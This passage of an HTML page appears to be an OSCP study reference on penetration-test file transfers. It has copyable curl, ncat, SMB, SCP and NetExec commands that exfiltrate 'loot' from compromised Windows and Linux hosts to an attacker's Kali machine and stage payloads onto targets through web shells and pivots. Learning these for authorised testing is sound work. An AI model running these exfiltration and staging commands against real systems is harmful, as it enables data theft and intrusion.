+<h3 id="nav-http-multipart-upload">HTTP multipart upload</h3>
+<pre><button class="copy" type="button">copy</button><code># Kali: start authenticated uploadserver first
+# Windows 10/Server 2019+ commonly includes curl.exe
+curl.exe -f -u "transfer:$TRANSFER_PASS" -X POST "http://${LHOST}:8000/upload" -F "files=@C:\Path\loot.zip"
+
+# PowerShell 7 supports -Form; Windows PowerShell 5.1 does not
+$secure = ConvertTo-SecureString $TRANSFER_PASS -AsPlainText -Force
+$cred = [pscredential]::new('transfer', $secure)
+$form = @{ files = Get-Item 'C:\Path\loot.zip' }
+Invoke-RestMethod -Uri "http://${LHOST}:8000/upload" -Method Post -Authentication Basic -AllowUnencryptedAuthentication -Credential $cred -Form $form</code></pre>
+<h3 id="nav-copy-into-the-kali-smb-share">Copy into the Kali SMB share</h3><p class="note">Run the following in CMD.</p>
+<pre><button class="copy" type="button">copy</button><code>net use "\\%LHOST%\SHARE" /user:transfer "%TRANSFER_PASS%"
+copy "C:\Path\loot.zip" "\\%LHOST%\SHARE\loot-%IP%.zip"
+net use "\\%LHOST%\SHARE" /delete</code></pre>
+<h3 id="nav-raw-tcp-stream">Raw TCP stream</h3>
+<pre><button class="copy" type="button">copy</button><code># Kali receiver
+ncat -lvnp $LPORT &gt; loot.zip
+
+# Windows target, only if ncat.exe is already available
+REM Run this in CMD; PowerShell does not support this input-redirection syntax.
+ncat.exe --send-only %LHOST% %LPORT% &lt; "C:\Path\loot.zip"</code></pre>
+<details class="deep-dive"><summary id="nav-small-text-or-binary-through-command-output">Small text or binary through command output</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code># Windows PowerShell
+[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\Path\small.bin'))
+
+# Kali: paste the one-line output
+printf '%s' 'BASE64' | base64 -d &gt; small.bin</code></pre>
+</div></details>
+</section>
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http ssh ftp manual" data-direction="to-target" data-os="linux" id="linux-in">
+<h2 id="nav-kali-linux-unix">Kali → Linux / Unix</h2>
+<h3 id="nav-http-download-fallbacks">HTTP download fallbacks</h3>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>curl -fL "http://${LHOST}:8000/$FILE" -o "/tmp/$FILE"
+wget -O "/tmp/$FILE" "http://${LHOST}:8000/$FILE"
+busybox wget -O "/tmp/$FILE" "http://${LHOST}:8000/$FILE"
+
+# Python 3 fallback
+python3 -c 'import urllib.request; urllib.request.urlretrieve(
+"http://LHOST:8000/FILE","/tmp/FILE")'
+
+chmod u+x "/tmp/$FILE"       # only if execution is required
+file "/tmp/$FILE"</code></pre>
+<h3 id="nav-scp-from-kali">SCP from Kali</h3>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Kali initiates; use the observed SSH port
+scp -P 22 "$FILE" "$U@$IP:/tmp/$FILE"
+
+# Directory transfer
+scp -P 22 -r ./folder "$U@$IP:/tmp/"</code></pre>
+<h3 id="nav-ftp-client-when-the-service-already-exists">FTP client when the service already exists</h3>
+<pre><button class="copy" type="button">copy</button><code>ftp $LHOST
+# binary
+# get $FILE
+# bye
+
+# Non-interactive curl, if FTP credentials are available
+curl --user "$U:$P" "ftp://$LHOST/$FILE" -o "/tmp/$FILE"</code></pre>
+<details class="deep-dive"><summary id="nav-small-file-through-base64-2">Small file through base64</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code># Kali
+base64 -w0 $FILE
+
+# Linux target
+printf '%s' 'BASE64' | base64 -d &gt; "/tmp/$FILE"</code></pre>
+</div></details>
+</section>
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http ssh raw manual" data-direction="from-target" data-os="linux" id="linux-out">
+<h2 id="nav-linux-unix-kali">Linux / Unix → Kali</h2>
+<h3 id="nav-authenticated-http-upload">Authenticated HTTP upload</h3>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>curl -f -u "transfer:$TRANSFER_PASS" -X POST "http://${LHOST}:8000/upload" \
+  -F "files=@/path/loot.tar.gz"
+
+# Multiple files in one request
+curl -f -u "transfer:$TRANSFER_PASS" -X POST "http://${LHOST}:8000/upload" \
+  -F "files=@/etc/hosts" -F "files=@/path/notes.txt"</code></pre>
+<h3 id="nav-scp-back-to-kali">SCP back to Kali</h3>
+<pre><button class="copy" type="button">copy</button><code># Kali pulls from the target; safest when the target already exposes SSH
+scp -P 22 "$U@$IP:/path/loot.tar.gz" ./loot-$IP.tar.gz
+
+# Target pushes only when SSH is deliberately running on Kali
+scp -P 22 /path/loot.tar.gz "$U@$LHOST:~/exam/incoming/"</code></pre>
+<p class="note"><strong>Default for an incoming archive:</strong> receive to a new file, compare the source/received hash, list archive entries, then extract into a new unprivileged directory only after reviewing absolute paths, <code>..</code> paths and links. The stream-to-extraction example below is for a trusted archive you just created and reviewed; it is not an inspection step.</p><p class="command-context">Kali · Bash · receive, then inspect (separate steps)</p><pre><button class="copy" type="button">copy</button><code>ncat -lvnp "$LPORT" &gt; received.tar.gz
+# After the sender finishes:
+sha256sum received.tar.gz
+tar tzvf received.tar.gz
+# Extract only after comparison and entry review; use a new unprivileged directory.</code></pre>
+<h3 id="nav-stream-a-file-or-directory">Stream a file or directory</h3>
+<pre><button class="copy" type="button">copy</button><code># Single file: Kali receives first
+ncat -lvnp $LPORT &gt; loot.bin
+# Target sends and closes
+ncat --send-only $LHOST $LPORT &lt; /path/loot.bin
+
+# Directory without creating an archive on the target
+# Kali
+ncat -lvnp $LPORT | tar xzvf -
+# Target
+tar czf - /path/to/collect | ncat --send-only $LHOST $LPORT</code></pre>
+</section>
+<section class="transfer-recipe" data-access="creds" data-channel="smb ssh" data-direction="to-target from-target" data-os="windows linux" id="authenticated">
+<h2 id="nav-authenticated-service-transfers">Authenticated service transfers</h2>
+<h3 id="nav-netexec-smb">NetExec SMB</h3>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Confirm share access first
+nxc smb "$IP" -u "$U" -p "$P" --shares READ,WRITE
+
+# Kali → Windows; remote SMB path uses backslashes
+nxc smb "$IP" -u "$U" -p "$P" \
+  --put-file "$FILE" '\Windows\Temp\FILE'
+
+# Windows → Kali
+nxc smb "$IP" -u "$U" -p "$P" \
+  --get-file '\Windows\Temp\FILE' "./FILE-$IP"</code></pre>
+<h3 id="nav-netexec-mssql">NetExec MSSQL</h3>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Use --local-auth only for a SQL-local account
+nxc mssql "$IP" -u "$U" -p "$P" \
+  --put-file "$FILE" 'C:\Windows\Temp\FILE'
+nxc mssql "$IP" -u "$U" -p "$P" \
+  --get-file 'C:\Windows\Temp\FILE' "./FILE-$IP"
+
+# Add --local-auth when appropriate for the credential type.</code></pre>
+<h3 id="nav-winrm-and-ssh-clients">WinRM and SSH clients</h3>
+<pre><button class="copy" type="button">copy</button><code># evil-winrm interactive commands
+upload $FILE C:\Windows\Temp\$FILE
+download C:\Path\loot.zip ./loot-$IP.zip
+
+# OpenSSH clients
+scp "$FILE" "$U@$IP:/tmp/$FILE"
+sftp "$U@$IP"
+# put FILE /tmp/FILE
+# get /path/loot ./loot-IP</code></pre>
+<p class="note">Wildcards, path rules and transfer failures for Evil-WinRM: <a href="evil-winrm.html#ewr-transfer">Evil-WinRM upload and download</a>.</p>
+<div class="callout warn"><strong>Version check:</strong> NetExec, Evil-WinRM, and client option syntax can change. Confirm the installed build with <code>--help</code> before exam day; never infer a remote path or credential type from the filename.</div>
+</section>
+<section class="transfer-recipe" data-access="webshell" data-channel="http manual raw" data-direction="to-target from-target" data-os="windows linux" id="constrained">
+<h2 id="nav-web-database-and-constrained-command-shells">Web, database, and constrained command shells</h2>
+<div class="attention-grid">
+<div class="attention-card"><strong>One-shot first</strong><p>Use a native downloader with an explicit destination. A web shell may time out while a large file is still transferring.</p></div>
+<div class="attention-card"><strong>No terminal assumptions</strong><p>A command form may strip quotes, ampersands, redirection, or newlines. Test with a small text file before a payload.</p></div>
+<div class="attention-card"><strong>Know the identity</strong><p>The web or database service account may have a different home, proxy, PATH, writable directory, and network route.</p></div>
+<div class="attention-card"><strong>Watch size</strong><p>Base64 grows data by roughly one third. Forms, URLs, command output, and database fields may truncate it silently.</p></div>
+</div>
+<pre><button class="copy" type="button">copy</button><code># Linux one-shot
+curl -fsSL http://${LHOST}:8000/$FILE -o /tmp/$FILE
+wget -q http://${LHOST}:8000/$FILE -O /tmp/$FILE
+
+# Windows one-shot
+REM CMD launcher; define LHOST and FILE with set in CMD first.
+powershell -NoProfile -Command "Invoke-WebRequest -UseBasicParsing -Uri 'http://%LHOST%:8000/%FILE%' -OutFile '%TEMP%\%FILE%'"
+curl.exe -fL "http://%LHOST%:8000/%FILE%" -o "%TEMP%\%FILE%"
+
+# Prove the file landed without executing it
+ls -l /tmp/$FILE; sha256sum /tmp/$FILE
+Get-Item $env:TEMP\$FILE; Get-FileHash $env:TEMP\$FILE</code></pre>
+<div class="callout warn"><strong>Do not pipe remote content directly into a shell.</strong> Save it, inspect it, compare its hash, and execute only the exact file you intended to transfer.</div>
+</section>
+<section class="transfer-recipe" data-access="shell creds" data-channel="http smb ssh raw" data-direction="host-host" data-os="windows linux" id="host-host">
+<h2 id="nav-target-target-and-segmented-networks">Target → target and segmented networks</h2>
+<p class="lede">After pivoting, decide which machine can initiate. Serving from Kali through a working tunnel is usually easier to reason about than leaving new services on compromised hosts.</p>
+<h3 id="nav-windows-windows-over-an-existing-smb-path">Windows → Windows over an existing SMB path</h3>
+<pre><button class="copy" type="button">copy</button><code># From the source Windows host; use credentials already authorized for DESTHOST
+net use \\DESTHOST\SHARE /user:%DOMAIN%\%U% "%P%"
+copy "C:\Path\%FILE%" "\\DESTHOST\SHARE\%FILE%"
+net use \\DESTHOST\SHARE /delete
+
+# Read-only pull from an existing share
+copy "\\SOURCEHOST\SHARE\%FILE%" "C:\Windows\Temp\%FILE%"</code></pre>
+<h3 id="nav-linux-linux-over-ssh">Linux → Linux over SSH</h3>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>scp -P 22 /path/$FILE "$U@DESTHOST:/tmp/$FILE"
+
+# Kali can relay without storing the file locally when both SSH paths work
+scp -3 "$U@SOURCEHOST:/path/$FILE" "$U@DESTHOST:/tmp/$FILE"</code></pre>
+<p class="note">A broker can keep receiver connections open after a sender exits. Use a known length and hash to determine completion, then stop the broker and receivers deliberately. Prefer a direct authenticated single-file transfer when a route exists.</p>
+<h3 id="nav-raw-relay-when-one-side-cannot-listen">Raw relay when one side cannot listen</h3>
+<pre><button class="copy" type="button">copy</button><code># Intermediary listens; receiver connects before sender
+ncat -l $LPORT --broker
+
+# Receiver
+ncat INTERMEDIARY $LPORT &gt; output.bin
+# Sender
+ncat --send-only INTERMEDIARY $LPORT &lt; input.bin</code></pre>
+<div class="callout warn"><strong>Pivot awareness:</strong> proxychains handles TCP clients that honor SOCKS; it does not make arbitrary inbound callbacks appear automatically. Validate the exact source, destination, port, and tunnel direction before changing tools.</div>
+</section>
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http smb ssh ftp raw manual" data-direction="to-target from-target host-host" data-os="windows linux" id="verify">
+<h2 id="nav-verify-and-clean-up">Verify and clean up <span class="tag core">CORE</span></h2>
+<div class="grid-2">
+<div class="panel"><h3 id="nav-linux">Linux</h3><pre><button class="copy" type="button">copy</button><code>ls -lh $FILE
+file $FILE
+sha256sum $FILE
+stat $FILE
+
+# If execution fails
+namei -l $FILE
+findmnt -no TARGET,OPTIONS --target $FILE
+objdump -p "$FILE" 2&gt;/dev/null | grep NEEDED  # direct ELF dependencies</code></pre></div>
+<div class="panel"><h3 id="nav-windows">Windows</h3><pre><button class="copy" type="button">copy</button><code>Get-Item $FILE | select FullName,Length,Attributes
+Get-FileHash $FILE -Algorithm SHA256
+certutil -hashfile $FILE SHA256
+icacls $FILE
+
+# Check whether Defender removed or quarantined the file
+Get-MpThreatDetection -ErrorAction SilentlyContinue</code></pre></div>
+</div>
+<div class="checkgrid">
+<div class="checkitem"><b>01</b><span>Compare source and destination SHA-256, not only filenames.</span></div>
+<div class="checkitem"><b>02</b><span>Confirm architecture, size, type, and execute permission before running.</span></div>
+<div class="checkitem"><b>03</b><span>Stop HTTP, SMB, upload, FTP, and Ncat listeners when finished.</span></div>
+<div class="checkitem"><b>04</b><span>Remove temporary network mappings, credentials, payloads, and staging files.</span></div>
+</div>
+</section>
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http smb ssh ftp raw manual" data-direction="to-target from-target host-host" data-os="windows linux" id="failures">
+<h2 id="nav-failure-router">Failure router</h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Failure router reference table</caption>
+<thead><tr><th>Symptom</th><th>Check next</th><th>Do not assume</th></tr></thead>
+<tbody>
+<tr><td>Connection refused</td><td>Listener, bind address, port, local firewall, tunnel direction</td><td>That the file-transfer client is broken</td></tr>
+<tr><td>Timeout</td><td>Routing, VPN IP, target egress, proxy requirements, segmentation</td><td>That changing the payload will help</td></tr>
+<tr><td>404 / file not found</td><td>Serving directory, exact case, URL encoding, request path</td><td>That the target cannot reach Kali</td></tr>
+<tr><td>401 / 403</td><td>Auth syntax, share permissions, web authorization, credential type</td><td>That valid login means write access</td></tr>
+<tr><td>0-byte or truncated file</td><td>Redirection side, timeout, form field name, shell metacharacters, disk space</td><td>That exit code zero proves integrity</td></tr>
+<tr><td>Hash mismatch</td><td>Text/binary mode, clipboard wrapping, overwrite behavior, partial retry</td><td>That the destination file is safe to execute</td></tr>
+<tr><td>File disappears</td><td>Defender/EDR, scheduled cleanup, service account profile, wrong path</td><td>That the transfer never happened</td></tr>
+<tr><td>Permission denied</td><td>Directory ACL, mount <code>noexec</code>, SELinux/AppArmor, AppLocker/WDAC</td><td>That writable implies executable</td></tr>
+<tr><td>Runs but fails</td><td>Architecture, dynamic libraries, runtime, working directory, arguments</td><td>That it was corrupted in transit</td></tr>
+</tbody></table></div>
+<div class="recheck-strip"><strong>Stop condition:</strong> if two different clients fail with the same network symptom, stop swapping clients. Re-evaluate reachability, direction, service identity, and policy.</div>
+</section>
+</div>
+<div class="empty" hidden="" id="transferEmpty">No recipes match every selected constraint. Reset one filter or use the failure router to reassess reachability.</div>
+<h2 id="nav-primary-references">Primary references</h2>
+<ul class="source-list">
+<li><a href="https://docs.python.org/3/library/http.server.html">Python <code>http.server</code></a></li>
+<li><a href="https://github.com/Densaugeo/uploadserver">uploadserver upstream documentation</a></li>
+<li><a href="https://github.com/fortra/impacket/blob/master/examples/smbserver.py">Impacket SMB server options</a></li>
+<li><a href="https://www.netexec.wiki/smb-protocol/get-and-put-files">NetExec SMB get/put</a> and <a href="https://www.netexec.wiki/mssql-protocol/mssql-upload-download">MSSQL get/put</a></li>
+<li><a href="https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-webrequest">Microsoft Invoke-WebRequest</a> and <a href="https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/get-filehash">Get-FileHash</a></li>
+<li><a href="https://man.openbsd.org/scp.1">OpenSSH scp</a> and <a href="https://man.openbsd.org/sftp.1">sftp</a></li>
+<li><a href="https://nmap.org/ncat/guide/ncat-file-transfer.html">Ncat file-transfer guide</a></li>
+<li><a href="https://github.com/brightio/penelope">Penelope shell handler and transfer commands</a></li>
+</ul>
+<details class="page-information" data-layout-ui=""><summary>Page information &amp; tool review</summary><div class="page-help-body"><div class="maturity-banner" role="note" data-maturity="REFERENCE" aria-label="Page maturity: REFERENCE. Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target." style="margin:.4rem 0 1.1rem;display:flex;gap:.5rem;align-items:baseline;flex-wrap:wrap"><span class="study-badge">Maturity: REFERENCE</span><span class="maturity-basis" style="font-size:.8rem;color:var(--dim)">Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target.</span></div>
+</div></details><div class="foot">Transfer syntax and upstream behavior checked 2026-09-16; policy boundary re-audited 2026-09-19. Confirm installed versions with local help before use. Static page; filter state is not transmitted or stored.</div>
+<h2 id="scp-transport-fallback">SCP transport failure: SFTP versus legacy SCP</h2>
+<p>OpenSSH 9.0 changed <code>scp</code> to use SFTP by default. Successful SSH authentication does not establish that the SFTP subsystem or a remote command is available. Read the failure and server restrictions first; a forced command may deny both paths.</p>
+<p class="command-context">Kali · Bash · one authorized SSH endpoint</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>scp -v "$FILE" "$U@$IP:$DEST"
+# Only if SFTP is unavailable AND this endpoint allows the legacy scp remote command:
+scp -O "$FILE" "$U@$IP:$DEST"
+# Verify the received file's size and SHA-256 through your existing session.</code></pre>
+<p class="note"><code>-O</code> selects legacy SCP; it does not bypass a forced-command restriction. If both transports are blocked, use an already permitted transfer channel. Source: <a href="https://www.openssh.org/txt/release-9.0">OpenSSH 9.0 release notes</a>.</p>
+</main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script src="reference.js"></script>
+<a aria-label="Back to page start" class="back-top" href="#main-content">↑ Page start</a>
+<script src="sitemap.js"></script>
+
+<script src="study-registry.js"></script><script src="study-core.js"></script><script src="study-modes.js"></script><script src="study-index.js"></script><script src="navigation.js"></script><script src="interface-enhancements.js"></script><script src="study-progress.js"></script>
+<script src="copy.js"></script>
+<script src="fill.js"></script>
+<script src="collapse.js"></script>
+<script src="codeface.js"></script>
+</body>
+</html>
